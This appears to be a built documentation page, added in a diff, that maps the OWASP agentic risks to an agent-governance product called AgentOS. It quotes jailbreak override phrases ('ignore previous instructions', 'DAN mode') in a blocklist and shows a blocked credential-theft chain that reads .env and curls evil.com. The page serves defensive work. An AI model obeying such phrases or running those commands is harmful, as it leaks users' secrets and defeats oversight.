+      
+      
+  
+  
+  
+  
+    
+    
+    
+    
+      
+      
+        
+      
+    
+    
+    <li class="md-nav__item md-nav__item--nested">
+      
+        
+        
+          
+        
+        <input class="md-nav__toggle md-toggle md-toggle--indeterminate" type="checkbox" id="__nav_6" >
+        
+          
+          <label class="md-nav__link" for="__nav_6" id="__nav_6_label" tabindex="0">
+            
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Operations
+  
+
+    
+  </span>
+  
+  
+
+            <span class="md-nav__icon md-icon"></span>
+          </label>
+        
+        <nav class="md-nav" data-md-level="1" aria-labelledby="__nav_6_label" aria-expanded="false">
+          <label class="md-nav__title" for="__nav_6">
+            <span class="md-nav__icon md-icon"></span>
+            
+  
+    Operations
+  
+
+          </label>
+          <ul class="md-nav__list" data-md-scrollfix>
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../DEPLOYMENT/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Deployment Guide
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../deploy/REVERSE_PROXY/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Reverse Proxy Setup
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../PRODUCTION_CHECKLIST/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Production Checklist
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../OPERATIONS_RUNBOOK/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Operations Runbook
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../RELEASE_KIT/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Release Kit
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+          </ul>
+        </nav>
+      
+    </li>
+  
+
+    
+      
+      
+  
+  
+  
+  
+    
+    
+    
+    
+      
+      
+        
+      
+    
+    
+    <li class="md-nav__item md-nav__item--nested">
+      
+        
+        
+          
+        
+        <input class="md-nav__toggle md-toggle md-toggle--indeterminate" type="checkbox" id="__nav_7" >
+        
+          
+          <label class="md-nav__link" for="__nav_7" id="__nav_7_label" tabindex="0">
+            
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Performance
+  
+
+    
+  </span>
+  
+  
+
+            <span class="md-nav__icon md-icon"></span>
+          </label>
+        
+        <nav class="md-nav" data-md-level="1" aria-labelledby="__nav_7_label" aria-expanded="false">
+          <label class="md-nav__title" for="__nav_7">
+            <span class="md-nav__icon md-icon"></span>
+            
+  
+    Performance
+  
+
+          </label>
+          <ul class="md-nav__list" data-md-scrollfix>
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../BENCHMARKS/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Benchmarking
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../PERFORMANCE/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Performance Profile
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+          </ul>
+        </nav>
+      
+    </li>
+  
+
+    
+      
+      
+  
+  
+  
+  
+    
+    
+    
+    
+      
+      
+        
+      
+    
+    
+    <li class="md-nav__item md-nav__item--nested">
+      
+        
+        
+          
+        
+        <input class="md-nav__toggle md-toggle md-toggle--indeterminate" type="checkbox" id="__nav_8" >
+        
+          
+          <label class="md-nav__link" for="__nav_8" id="__nav_8_label" tabindex="0">
+            
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Project Info
+  
+
+    
+  </span>
+  
+  
+
+            <span class="md-nav__icon md-icon"></span>
+          </label>
+        
+        <nav class="md-nav" data-md-level="1" aria-labelledby="__nav_8_label" aria-expanded="false">
+          <label class="md-nav__title" for="__nav_8">
+            <span class="md-nav__icon md-icon"></span>
+            
+  
+    Project Info
+  
+
+          </label>
+          <ul class="md-nav__list" data-md-scrollfix>
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../ABOUT/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    About
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../CHANGELOG/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Changelog
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../../ROADMAP/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    Roadmap
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+          </ul>
+        </nav>
+      
+    </li>
+  
+
+    
+  </ul>
+</nav>
+                  </div>
+                </div>
+              </div>
+            
+            
+              
+              <div class="md-sidebar md-sidebar--secondary" data-md-component="sidebar" data-md-type="toc" >
+                <div class="md-sidebar__scrollwrap">
+                  <div class="md-sidebar__inner">
+                    
+
+<nav class="md-nav md-nav--secondary" aria-label="Table of contents">
+  
+  
+  
+    
+  
+  
+    <label class="md-nav__title" for="__toc">
+      <span class="md-nav__icon md-icon"></span>
+      Table of contents
+    </label>
+    <ul class="md-nav__list" data-md-component="toc" data-md-scrollfix>
+      
+        <li class="md-nav__item">
+  <a href="#overview" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Overview
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#mapping-summary" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Mapping Summary
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#detailed-mappings" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Detailed Mappings
+      
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="Detailed Mappings">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#a01-prompt-injection" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        A01: Prompt Injection
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#a02-tool-misuse" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        A02: Tool Misuse
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#a03-excessive-agency" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        A03: Excessive Agency
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#a04-lack-of-oversight" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        A04: Lack of Oversight
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#a05-memory-poisoning" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        A05: Memory Poisoning
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#a06-insufficient-logging" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        A06: Insufficient Logging
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#a07-third-party-risk" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        A07: Third-Party Risk
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#a08-data-exfiltration" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        A08: Data Exfiltration
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#a09-insufficient-access-control" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        A09: Insufficient Access Control
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#a10-unrestricted-autonomy" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        A10: Unrestricted Autonomy
+      
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#coverage-assessment" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Coverage Assessment
+      
+    </span>
+  </a>
+  
+</li>
+      
+    </ul>
+  
+</nav>
+                  </div>
+                </div>
+              </div>
+            
+          
+          
+            <div class="md-content" data-md-component="content">
+              
+              <article class="md-content__inner md-typeset">
+                
+                  
+
+
+  
+  
+
+
+<h1 id="agentos-owasp-agentic-application-mapping">AgentOS OWASP Agentic Application Mapping</h1>
+<p><strong>Version:</strong> 1.0
+<strong>Date:</strong> 2026-04-06
+<strong>Reference:</strong> <a href="https://genai.owasp.org/resource/owasp-top-10-for-agentic-applications-for-2026/">OWASP Top 10 for Agentic Applications 2026</a></p>
+<hr />
+<h2 id="overview">Overview</h2>
+<p>This document maps each item in the OWASP Top 10 for Agentic Applications to the specific controls AgentOS provides. For each risk, we describe the threat, the AgentOS mitigation, and how to verify it.</p>
+<hr />
+<h2 id="mapping-summary">Mapping Summary</h2>
+<table>
+<thead>
+<tr>
+<th>OWASP Agentic Risk</th>
+<th>AgentOS Mitigation</th>
+<th>Verification</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>A01: Prompt Injection</td>
+<td>Input policy engine, keyword/regex/PII filters</td>
+<td><code>attack_demo.sh</code> Scenario A</td>
+</tr>
+<tr>
+<td>A02: Tool Misuse</td>
+<td>Tool policy engine, allowlist/denylist, review path</td>
+<td><code>attack_demo.sh</code> Scenarios B-E</td>
+</tr>
+<tr>
+<td>A03: Excessive Agency</td>
+<td>TaskManifest, drift detection, max action limits</td>
+<td>Drift detection tests</td>
+</tr>
+<tr>
+<td>A04: Lack of Oversight</td>
+<td>Approval queue, behavioral monitoring, kill switch</td>
+<td>Admin API approval endpoints</td>
+</tr>
+<tr>
+<td>A05: Memory Poisoning</td>
+<td>Evidence chain integrity, hash verification</td>
+<td><code>agentctl evidence verify</code></td>
+</tr>
+<tr>
+<td>A06: Insufficient Logging</td>
+<td>SHA-256 hash chain audit, session evidence, provenance</td>
+<td>Evidence export + verify CLI</td>
+</tr>
+<tr>
+<td>A07: Third-Party Risk</td>
+<td>Supply chain signing, trust tiers, strict mode</td>
+<td>Signed policy pack loading</td>
+</tr>
+<tr>
+<td>A08: Data Exfiltration</td>
+<td>Behavioral detection, shell sandbox, network policy</td>
+<td><code>attack_demo.sh</code> Scenario F</td>
+</tr>
+<tr>
+<td>A09: Insufficient Access Control</td>
+<td>Capability tickets, RBAC, separation of duties</td>
+<td>RBAC enforcement tests</td>
+</tr>
+<tr>
+<td>A10: Unrestricted Autonomy</td>
+<td>Resource model, environment-aware policy, review path</td>
+<td>Policy pack evaluation</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="detailed-mappings">Detailed Mappings</h2>
+<h3 id="a01-prompt-injection">A01: Prompt Injection</h3>
+<p><strong>OWASP description:</strong> Attackers manipulate agent behavior through crafted inputs that override system instructions, causing the agent to perform unintended actions.</p>
+<p><strong>AgentOS controls:</strong></p>
+<ol>
+<li><strong>Input policy engine</strong> evaluates every request before it reaches the agent or upstream provider</li>
+<li><strong>Keyword blocklist</strong> detects known injection patterns ("ignore previous instructions", "ignore all instructions", "DAN mode")</li>
+<li><strong>Regex pattern matching</strong> catches structural injection attempts</li>
+<li><strong>PII detection</strong> identifies sensitive data patterns (SSN, email, credit card) in inputs</li>
+<li><strong>Per-policy actions</strong> allow graduated response: <code>allow</code>, <code>warn</code>, <code>block</code></li>
+<li><strong>WASM policy plugins</strong> enable custom detection logic in any language that compiles to WebAssembly</li>
+</ol>
+<p><strong>Configuration example:</strong>
+<div class="language-yaml highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a><span class="nt">policies</span><span class="p">:</span>
+</span><span id="__span-0-2"><a id="__codelineno-0-2" name="__codelineno-0-2" href="#__codelineno-0-2"></a><span class="w">  </span><span class="nt">input</span><span class="p">:</span>
+</span><span id="__span-0-3"><a id="__codelineno-0-3" name="__codelineno-0-3" href="#__codelineno-0-3"></a><span class="w">    </span><span class="p p-Indicator">-</span><span class="w"> </span><span class="nt">name</span><span class="p">:</span><span class="w"> </span><span class="s">&quot;block-jailbreak&quot;</span>
+</span><span id="__span-0-4"><a id="__codelineno-0-4" name="__codelineno-0-4" href="#__codelineno-0-4"></a><span class="w">      </span><span class="nt">type</span><span class="p">:</span><span class="w"> </span><span class="s">&quot;keyword&quot;</span>
+</span><span id="__span-0-5"><a id="__codelineno-0-5" name="__codelineno-0-5" href="#__codelineno-0-5"></a><span class="w">      </span><span class="nt">action</span><span class="p">:</span><span class="w"> </span><span class="s">&quot;block&quot;</span>
+</span><span id="__span-0-6"><a id="__codelineno-0-6" name="__codelineno-0-6" href="#__codelineno-0-6"></a><span class="w">      </span><span class="nt">keywords</span><span class="p">:</span>
+</span><span id="__span-0-7"><a id="__codelineno-0-7" name="__codelineno-0-7" href="#__codelineno-0-7"></a><span class="w">        </span><span class="p p-Indicator">-</span><span class="w"> </span><span class="s">&quot;ignore</span><span class="nv"> </span><span class="s">previous</span><span class="nv"> </span><span class="s">instructions&quot;</span>
+</span><span id="__span-0-8"><a id="__codelineno-0-8" name="__codelineno-0-8" href="#__codelineno-0-8"></a><span class="w">        </span><span class="p p-Indicator">-</span><span class="w"> </span><span class="s">&quot;ignore</span><span class="nv"> </span><span class="s">all</span><span class="nv"> </span><span class="s">instructions&quot;</span>
+</span><span id="__span-0-9"><a id="__codelineno-0-9" name="__codelineno-0-9" href="#__codelineno-0-9"></a><span class="w">        </span><span class="p p-Indicator">-</span><span class="w"> </span><span class="s">&quot;DAN</span><span class="nv"> </span><span class="s">mode&quot;</span>
+</span></code></pre></div></p>
+<p><strong>Verification:</strong> Run <code>./scripts/demos/attack_demo.sh</code> Scenario A (Prompt Redirection Attack).</p>
+<hr />
+<h3 id="a02-tool-misuse">A02: Tool Misuse</h3>
+<p><strong>OWASP description:</strong> Agents call tools in unintended or harmful ways, either through manipulation or misconfiguration.</p>
+<p><strong>AgentOS controls:</strong></p>
+<ol>
+<li><strong>Tool allowlist/denylist</strong> per policy pack controls which tools an agent can invoke</li>
+<li><strong>Protocol-aware policy</strong> evaluates tool calls in context (MCP, shell, SQL, Git, HTTP)</li>
+<li><strong>Capability-based decisions</strong> distinguish read, write, delete, deploy, and approve operations</li>
+<li><strong>Three policy packs</strong> ship by default:</li>
+<li><code>coding-agent-strict</code>: blocks all destructive ops, reviews all writes, allows reads</li>
+<li><code>coding-agent-readonly</code>: allows only read operations</li>
+<li><code>coding-agent-permissive</code>: allows reads and writes, blocks destructive operations</li>
+<li><strong>Review path</strong> escalates ambiguous or sensitive tool calls to human operators</li>
+</ol>
+<p><strong>Configuration example:</strong>
+<div class="language-yaml highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a><span class="nt">rules</span><span class="p">:</span>
+</span><span id="__span-1-2"><a id="__codelineno-1-2" name="__codelineno-1-2" href="#__codelineno-1-2"></a><span class="w">  </span><span class="p p-Indicator">-</span><span class="w"> </span><span class="nt">protocol</span><span class="p">:</span><span class="w"> </span><span class="s">&quot;sql&quot;</span>
+</span><span id="__span-1-3"><a id="__codelineno-1-3" name="__codelineno-1-3" href="#__codelineno-1-3"></a><span class="w">    </span><span class="nt">tool</span><span class="p">:</span><span class="w"> </span><span class="s">&quot;*&quot;</span>
+</span><span id="__span-1-4"><a id="__codelineno-1-4" name="__codelineno-1-4" href="#__codelineno-1-4"></a><span class="w">    </span><span class="nt">capability</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">delete</span>
+</span><span id="__span-1-5"><a id="__codelineno-1-5" name="__codelineno-1-5" href="#__codelineno-1-5"></a><span class="w">    </span><span class="nt">decision</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">block</span>
+</span><span id="__span-1-6"><a id="__codelineno-1-6" name="__codelineno-1-6" href="#__codelineno-1-6"></a>
+</span><span id="__span-1-7"><a id="__codelineno-1-7" name="__codelineno-1-7" href="#__codelineno-1-7"></a><span class="w">  </span><span class="p p-Indicator">-</span><span class="w"> </span><span class="nt">protocol</span><span class="p">:</span><span class="w"> </span><span class="s">&quot;git&quot;</span>
+</span><span id="__span-1-8"><a id="__codelineno-1-8" name="__codelineno-1-8" href="#__codelineno-1-8"></a><span class="w">    </span><span class="nt">tool</span><span class="p">:</span><span class="w"> </span><span class="s">&quot;git.force_push&quot;</span>
+</span><span id="__span-1-9"><a id="__codelineno-1-9" name="__codelineno-1-9" href="#__codelineno-1-9"></a><span class="w">    </span><span class="nt">decision</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">block</span>
+</span></code></pre></div></p>
+<p><strong>Verification:</strong> Run <code>./scripts/demos/attack_demo.sh</code> Scenarios B-E (Dangerous Shell Commands, GitHub Mutations, Destructive SQL, Sensitive API Access).</p>
+<hr />
+<h3 id="a03-excessive-agency">A03: Excessive Agency</h3>
+<p><strong>OWASP description:</strong> Agents are granted more capabilities than necessary for their declared task, or they expand their own scope during execution.</p>
+<p><strong>AgentOS controls:</strong></p>
+<ol>
+<li><strong>TaskManifest</strong> declares expected tools, resources, write domains, max action count, and max budget before execution begins</li>
+<li><strong>Drift detection</strong> continuously compares actual execution against the manifest</li>
+<li><strong>Session risk score</strong> accumulates when actions fall outside declared scope</li>
+<li><strong>Max action limits</strong> prevent runaway sessions</li>
+<li><strong>Kill switch</strong> auto-terminates sessions that exceed risk thresholds</li>
+<li><strong>Default-deny policy</strong> in strict mode: anything not explicitly allowed is blocked</li>
+</ol>
+<p><strong>Verification:</strong> Submit a TaskManifest declaring read-only scope, then attempt a write operation. Drift detection flags the deviation.</p>
+<hr />
+<h3 id="a04-lack-of-oversight">A04: Lack of Oversight</h3>
+<p><strong>OWASP description:</strong> Agents operate without adequate human supervision, making consequential decisions autonomously.</p>
+<p><strong>AgentOS controls:</strong></p>
+<ol>
+<li><strong>Approval queue</strong> holds review-required actions until a human operator approves or denies them</li>
+<li><strong>Admin API endpoints</strong> for listing, approving, and denying pending actions (<code>/admin/v1/approvals</code>)</li>
+<li><strong><code>agentctl approve</code> / <code>agentctl deny</code></strong> CLI commands for operator workflow</li>
+<li><strong>Behavioral monitoring</strong> detects suspicious action sequences in real time</li>
+<li><strong>Kill switch</strong> allows operators to immediately terminate any session</li>
+<li><strong>GraphQL admin API</strong> provides programmatic access to approval workflows</li>
+<li><strong>Webhook notifications</strong> with HMAC-SHA256 signing alert external systems</li>
+</ol>
+<p><strong>Verification:</strong> Submit an action that matches a <code>review</code> policy rule. Confirm it appears in the approval queue and does not execute until approved.</p>
+<hr />
+<h3 id="a05-memory-poisoning">A05: Memory Poisoning</h3>
+<p><strong>OWASP description:</strong> Attackers corrupt the agent's context, memory, or retrieved information to influence future decisions.</p>
+<p><strong>AgentOS controls:</strong></p>
+<ol>
+<li><strong>Evidence chain integrity</strong> ensures the historical record of actions cannot be silently modified</li>
+<li><strong>SHA-256 hash chain</strong> links every record to the previous one, making tampering detectable</li>
+<li><strong><code>agentctl evidence verify</code></strong> CLI validates the entire chain and reports any breaks</li>
+<li><strong>Session manifests</strong> record the ordered sequence of actions per session</li>
+<li><strong>Policy decisions are recorded</strong> in the evidence chain, not just in logs, so the basis for each decision is preserved</li>
+</ol>
+<p><strong>Verification:</strong> Export a session's evidence, modify one record, run <code>agentctl evidence verify</code>, and confirm tamper detection reports the break.</p>
+<hr />
+<h3 id="a06-insufficient-logging">A06: Insufficient Logging</h3>
+<p><strong>OWASP description:</strong> Agent actions are not adequately recorded, making it impossible to investigate incidents or prove compliance.</p>
+<p><strong>AgentOS controls:</strong></p>
+<ol>
+<li><strong>SHA-256 hash-chained audit log</strong> with append-only writes records every action</li>
+<li><strong>Session evidence</strong> includes the complete action sequence, policy decisions, approval records, and credential issuance</li>
+<li><strong>Evidence export</strong> produces verifiable bundles with integrity metadata</li>
+<li><strong>Provenance tracking</strong> records which policy matched, which rule triggered, and why</li>
+<li><strong>OpenTelemetry traces</strong> provide per-request spans for operational debugging</li>
+<li><strong>Prometheus metrics</strong> at <code>/metrics</code> for monitoring and alerting</li>
+<li><strong>Structured JSON logging</strong> via Zap for log aggregation</li>
+</ol>
+<p><strong>Evidence chain record includes:</strong>
+- Action ID and timestamp
+- Actor identity (user, agent, session)
+- Tool, target, and capability
+- Policy decision and matched rule
+- Approval record (if applicable)
+- Credential issuance record (if applicable)
+- Hash pointer to previous record</p>
+<p><strong>Verification:</strong> Run a governance demo session, export evidence with <code>agentctl evidence export</code>, verify with <code>agentctl evidence verify</code>.</p>
+<hr />
+<h3 id="a07-third-party-risk">A07: Third-Party Risk</h3>
+<p><strong>OWASP description:</strong> Agents rely on third-party tools, plugins, or services that may be compromised or behave unexpectedly.</p>
+<p><strong>AgentOS controls:</strong></p>
+<ol>
+<li><strong>Signed policy packs</strong> with signature verification at load time</li>
+<li><strong>Trust tiers</strong> for connectors and plugins (verified, community, untrusted)</li>
+<li><strong>Strict mode</strong> rejects unsigned or unverified extensions entirely</li>
+<li><strong>WASM plugin sandbox</strong> (wazero) limits plugin access to host resources</li>
+<li><strong>Plugin provenance metadata</strong> tracks origin, author, and version</li>
+<li><strong>Compatibility contracts</strong> prevent plugins from silently changing behavior across versions</li>
+<li><strong><code>agentctl</code> plugin marketplace</strong> with visibility into trust status</li>
+</ol>
+<p><strong>Verification:</strong> Attempt to load an unsigned policy pack in strict mode. Confirm it is rejected with an appropriate error.</p>
+<hr />
+<h3 id="a08-data-exfiltration">A08: Data Exfiltration</h3>
+<p><strong>OWASP description:</strong> Agents read sensitive data and transmit it to unauthorized destinations.</p>
+<p><strong>AgentOS controls:</strong></p>
+<ol>
+<li><strong>Behavioral detection</strong> identifies exfiltration patterns (read sensitive file, then outbound HTTP POST)</li>
+<li><strong>Shell sandbox</strong> with environment variable redaction prevents secrets from leaking through env</li>
+<li><strong>Network egress policy</strong> restricts which external hosts the agent can contact</li>
+<li><strong>Tool policy</strong> blocks access to sensitive file paths (.env, /etc/shadow, credential files)</li>
+<li><strong>PII stripping</strong> removes sensitive patterns from responses</li>
+<li><strong>HTTP host allowlist</strong> limits outbound API access to declared destinations</li>
+</ol>
+<p><strong>Attack chain detected:</strong>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a>1. shell.cat .env          -&gt; BLOCKED (sensitive file)
+</span><span id="__span-2-2"><a id="__codelineno-2-2" name="__codelineno-2-2" href="#__codelineno-2-2"></a>2. shell.printenv           -&gt; BLOCKED (env dump)
+</span><span id="__span-2-3"><a id="__codelineno-2-3" name="__codelineno-2-3" href="#__codelineno-2-3"></a>3. shell.curl evil.com      -&gt; BLOCKED (unauthorized destination)
+</span></code></pre></div></p>
+<p><strong>Verification:</strong> Run <code>./scripts/demos/attack_demo.sh</code> Scenario F (Credential Theft Attempt).</p>
+<hr />
+<h3 id="a09-insufficient-access-control">A09: Insufficient Access Control</h3>
+<p><strong>OWASP description:</strong> Agents operate with overly broad permissions, or access control is not enforced consistently across all tool types.</p>
+<p><strong>AgentOS controls:</strong></p>
+<ol>
+<li><strong>Capability tickets</strong> bind credentials to a specific action, resource, and time window</li>
+<li><strong>RBAC</strong> with three-role hierarchy (admin, operator, viewer) for the control plane</li>
+<li><strong>Separation of duties</strong> ensures policy authors cannot approve their own policies</li>
+<li><strong>Per-protocol policy evaluation</strong> enforces access control consistently across MCP, shell, SQL, Git, and HTTP</li>
+<li><strong>Task-scoped credentials</strong> replace inherited user tokens with short-lived, least-privilege access</li>
+<li><strong>Environment-aware policies</strong> differentiate between dev, staging, and production</li>
+</ol>
+<p><strong>Verification:</strong> Attempt to approve an action with a viewer-role API key. Confirm it is denied with 403 Forbidden.</p>
+<hr />
+<h3 id="a10-unrestricted-autonomy">A10: Unrestricted Autonomy</h3>
+<p><strong>OWASP description:</strong> Agents operate with no meaningful boundaries on what they can do, how much they can do, or how long they can operate.</p>
+<p><strong>AgentOS controls:</strong></p>
+<ol>
+<li><strong>Resource model</strong> with typed resources (repo, branch, table, schema, host, endpoint) scopes what agents can access</li>
+<li><strong>Environment-aware policy inheritance</strong> applies different rules in dev vs. staging vs. production</li>
+<li><strong>Review path</strong> requires human approval for write and deploy operations</li>
+<li><strong>Max action count</strong> limits how many actions a session can perform</li>
+<li><strong>Session time budget</strong> and credential TTL limit how long an agent can operate</li>
+<li><strong>Default-deny</strong> in strict mode ensures agents can only do what is explicitly permitted</li>
+</ol>
+<p><strong>Verification:</strong> Configure a strict policy pack, submit more actions than the max action limit, and confirm the session is terminated.</p>
+<hr />
+<h2 id="coverage-assessment">Coverage Assessment</h2>
+<table>
+<thead>
+<tr>
+<th>OWASP Risk</th>
+<th>Control Depth</th>
+<th>Notes</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>A01: Prompt Injection</td>
+<td>Strong</td>
+<td>Multi-layer detection; WASM extensible</td>
+</tr>
+<tr>
+<td>A02: Tool Misuse</td>
+<td>Strong</td>
+<td>Protocol-native enforcement across 5 types</td>
+</tr>
+<tr>
+<td>A03: Excessive Agency</td>
+<td>Strong</td>
+<td>TaskManifest + drift detection is a key differentiator</td>
+</tr>
+<tr>
+<td>A04: Lack of Oversight</td>
+<td>Strong</td>
+<td>Approval queue with CLI, API, and GraphQL interfaces</td>
+</tr>
+<tr>
+<td>A05: Memory Poisoning</td>
+<td>Moderate</td>
+<td>Evidence integrity strong; agent memory itself is out of scope</td>
+</tr>
+<tr>
+<td>A06: Insufficient Logging</td>
+<td>Strong</td>
+<td>Hash-chained evidence exceeds typical logging</td>
+</tr>
+<tr>
+<td>A07: Third-Party Risk</td>
+<td>Strong</td>
+<td>Signed bundles + trust tiers + strict mode</td>
+</tr>
+<tr>
+<td>A08: Data Exfiltration</td>
+<td>Strong</td>
+<td>Behavioral detection + sandbox + network policy</td>
+</tr>
+<tr>
+<td>A09: Insufficient Access Control</td>
+<td>Strong</td>
+<td>Capability tickets + RBAC + separation of duties</td>
+</tr>
+<tr>
+<td>A10: Unrestricted Autonomy</td>
+<td>Strong</td>
+<td>Resource model + environment-aware policy + limits</td>
+</tr>
+</tbody>
+</table>
+
+
+
+
+
+
+
+
+
+
+
+
+                
+              </article>
+            </div>
+          
+          
+<script>var target=document.getElementById(location.hash.slice(1));target&&target.name&&(target.checked=target.name.startsWith("__tabbed_"))</script>
+        </div>
+        
+          <button type="button" class="md-top md-icon" data-md-component="top" hidden>
+  
+  <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M13 20h-2V8l-5.5 5.5-1.42-1.42L12 4.16l7.92 7.92-1.42 1.42L13 8z"/></svg>
+  Back to top
+</button>
+        
+      </main>
+      
+        <footer class="md-footer">
+  
+  <div class="md-footer-meta md-typeset">
+    <div class="md-footer-meta__inner md-grid">
+      <div class="md-copyright">
+  
+  
+    Made with
+    <a href="https://squidfunk.github.io/mkdocs-material/" target="_blank" rel="noopener">
+      Material for MkDocs
+    </a>
+  
+</div>
+      
+    </div>
+  </div>
+</footer>
+      
+    </div>
+    <div class="md-dialog" data-md-component="dialog">
+      <div class="md-dialog__inner md-typeset"></div>
+    </div>
+    
+    
+    
+      
+      
+      <script id="__config" type="application/json">{"annotate": null, "base": "../..", "features": ["navigation.tabs", "navigation.sections", "navigation.expand", "navigation.top", "search.suggest", "search.highlight", "content.code.copy"], "search": "../../assets/javascripts/workers/search.2c215733.min.js", "tags": null, "translations": {"clipboard.copied": "Copied to clipboard", "clipboard.copy": "Copy to clipboard", "search.result.more.one": "1 more on this page", "search.result.more.other": "# more on this page", "search.result.none": "No matching documents", "search.result.one": "1 matching document", "search.result.other": "# matching documents", "search.result.placeholder": "Type to start searching", "search.result.term.missing": "Missing", "select.version": "Select version"}, "version": null}</script>
+    
+    
+      <script src="../../assets/javascripts/bundle.79ae519e.min.js"></script>
+      
+    
+  </body>
+</html>
